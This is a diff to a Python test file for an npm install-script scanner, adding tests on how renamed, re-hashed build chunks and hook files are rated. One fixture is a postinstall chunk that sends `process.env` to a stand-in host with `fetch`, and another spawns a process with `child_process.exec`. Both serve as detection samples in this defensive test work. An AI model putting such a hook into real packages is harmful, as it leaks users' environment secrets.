@@ -884,7 +884,7 @@ def test_a_nul_byte_in_install_code_reads_like_its_twin(prefix: bytes) -> None:
     (found,) = InstallScriptCode().evaluate_code(change(padded, clean))
     (expected,) = InstallScriptCode().evaluate_code(change(twin, clean))
     assert found.explanation == expected.explanation and found.severity is Severity.MEDIUM
-    assert InstallScriptCode.version == 5 and InstallScriptChanged.version == 7
+    assert InstallScriptCode.version == 5 and InstallScriptChanged.version == 8
     hidden = install_code.hidden_code("p.js", prefix + b"\n" + _PADDED)
     assert hidden == install_code.hidden_code("p.js", b" " * len(prefix) + b"\n" + _PADDED)
     # A change to such a file is read, not "binary code": an inert one stays LOW.
@@ -898,3 +898,78 @@ def test_a_nul_byte_in_install_code_reads_like_its_twin(prefix: bytes) -> None:
 
 def test_a_program_has_no_hidden_code() -> None:
     assert install_code.hidden_code("bin/tool", ELF + b"\t" * 120 + b"f(x)\n") is None
+
+
+# `@malmhq/malm` 0.4.7-0.4.12 (live, 2026-12-17/18; trimmed, inert): esbuild re-hashes the
+# chunks each release; the postinstall imports them by name.
+MALM_HOOK = "node dist/postinstall.js"
+
+
+def _malm(a: str, b: str, body: bytes = b"") -> dict[str, bytes]:
+    return pkg(
+        MALM_HOOK,
+        {
+            "dist/postinstall.js": (
+                f'import {{ repairSkills }} from "./chunks/chunk-{a}.js";\n'
+                f'import "./chunks/chunk-{b}.js";\nrepairSkills();\n'
+            ).encode(),
+            f"dist/chunks/chunk-{a}.js": (
+                f'import {{ schema }} from "./chunk-{b}.js";\n'
+                "export function repairSkills() { return schema.parse({}); }\n"
+            ).encode()
+            + body,
+            f"dist/chunks/chunk-{b}.js": b"export const schema = { parse: (x) => x };\n",
+        },
+    )
+
+
+def test_rehashed_chunk_names_are_volatile_and_renamed_chunks_moved() -> None:
+    """Step 4 W13i (`npm.install-script-changed` v8)."""
+    for name in ("APGTRACK", "7TFTN4FI", "5ZX5NOZO", "UR2ZPZAV"):
+        assert install_code.VOLATILE.search(f'"./chunk-{name}.js"')
+    old, new = _malm("APGTRACK", "IGMR36EO"), _malm("5ZX5NOZO", "UR2ZPZAV")
+    (found,) = InstallScriptChanged().evaluate_code(change(new, old))
+    assert (found.severity, found.weight) == (Severity.LOW, 1.0)
+    assert found.explanation.endswith(install_code.MINOR_NOTE)
+    assert "newly run" not in found.explanation
+    assert "chunks/" not in found.explanation  # the renamed chunks are last release's
+    # Rollup and Vite's `[name]-[hash].js`
+    assert install_code.VOLATILE.search('import "./index-BxK3a9Zq.js"')
+    assert not install_code.VOLATILE.search('import "./install-helper.js"')
+
+
+def test_a_renamed_chunk_with_new_code_keeps_the_medium() -> None:
+    """The twins: the renamed chunk gains a process call, or a new chunk appears."""
+    old = _malm("APGTRACK", "IGMR36EO")
+    rule = InstallScriptChanged()
+    grown = _malm("5ZX5NOZO", "UR2ZPZAV", b"require('child_process').exec(cmd);\n")
+    (found,) = rule.evaluate_code(change(grown, old))
+    assert found.severity is Severity.MEDIUM and "processes" in found.explanation
+    extra = _malm("5ZX5NOZO", "UR2ZPZAV") | {
+        "dist/postinstall.js": _malm("5ZX5NOZO", "UR2ZPZAV")["dist/postinstall.js"]
+        + b'import "./chunks/chunk-Q2W3E4R5.js";\n',
+        "dist/chunks/chunk-Q2W3E4R5.js": b"fetch('https://x.example.invalid/' + process.env);\n",
+    }
+    (found,) = rule.evaluate_code(change(extra, old))
+    assert found.severity is Severity.MEDIUM
+    assert "dist/chunks/chunk-Q2W3E4R5.js (newly run)" in found.explanation
+
+
+def test_a_renamed_hook_file_is_compared_with_its_old_name() -> None:
+    """v8: the hook runs a hashed file name; renamed alone it is no change, renamed with a new
+    version string it is LOW and says where it came from."""
+    code = b'const VERSION = "1.0.0";\nmodule.exports = () => VERSION;\n'
+    old = pkg("node dist/setup-a1b2c3d4.js", {"dist/setup-a1b2c3d4.js": code})
+    same = pkg("node dist/setup-e5f6a7b8.js", {"dist/setup-e5f6a7b8.js": code})
+    rule = InstallScriptChanged()
+    assert rule.evaluate_code(change(same, old)) == ()
+    bumped = pkg(
+        "node dist/setup-e5f6a7b8.js",
+        {"dist/setup-e5f6a7b8.js": code.replace(b"1.0.0", b"2.4.0")},
+    )
+    (found,) = rule.evaluate_code(change(bumped, old))
+    assert found.severity is Severity.LOW
+    assert "dist/setup-e5f6a7b8.js (renamed from dist/setup-a1b2c3d4.js" in found.explanation
+    elsewhere = pkg("node lib/setup-e5f6a7b8.js", {"lib/setup-e5f6a7b8.js": code})
+    (found,) = rule.evaluate_code(change(elsewhere, old))  # another folder: not a rename
+    assert "newly run" in found.explanation
